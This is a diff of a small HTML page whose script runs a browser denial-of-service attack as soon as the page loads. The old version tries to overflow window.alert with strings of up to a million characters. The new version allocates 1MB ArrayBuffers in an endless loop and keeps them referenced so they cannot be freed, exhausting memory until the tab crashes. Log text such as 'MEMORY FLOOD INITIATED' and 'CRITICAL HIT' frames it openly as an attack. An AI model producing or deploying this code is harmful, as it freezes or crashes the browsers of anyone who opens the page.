@@ -1,27 +1,32 @@
 <!DOCTYPE html>
-<html style="background:#000;color:#f00;font-family:monospace;">
+<html style="background:#000;color:#0f0;font-family:monospace;">
 <body>
-    <div id="log">SLEDGEHAMMER ENGAGED...</div>
+    <div id="log">MEMORY FLOOD INITIATED...</div>
     <script>
         const log = (m) => document.getElementById('log').innerHTML += `<br>> ${m}`;
         
-        async function hammer() {
-            // We are going to push 100K, 500K, then 1 Million characters
-            const levels = [100000, 500000, 1000000]; 
+        async function flood() {
+            let leak = [];
+            let count = 0;
             
-            for (let size of levels) {
-                log(`Attempting ${size} byte overflow...`);
+            log('Allocating heap chunks...');
+            
+            // We loop indefinitely, creating 1MB chunks of data
+            while(true) {
                 try {
-                    let payload = "A".repeat(size);
-                    window.alert(payload); 
+                    // Create a massive ArrayBuffer and store it in an array to prevent GC
+                    leak.push(new ArrayBuffer(1024 * 1024)); 
+                    count++;
+                    if (count % 10 === 0) {
+                        log(`Allocated ${count}MB...`);
+                    }
                 } catch(e) {
-                    log(`Level ${size} failed: ${e.message}`);
+                    log('CRITICAL HIT: ' + e.message);
+                    break; 
                 }
-                // Small delay to prevent the browser from optimizing the loop away
-                await new Promise(r => setTimeout(r, 500));
             }
         }
-        window.onload = hammer;
+        window.onload = flood;
     </script>
 </body>
 </html>
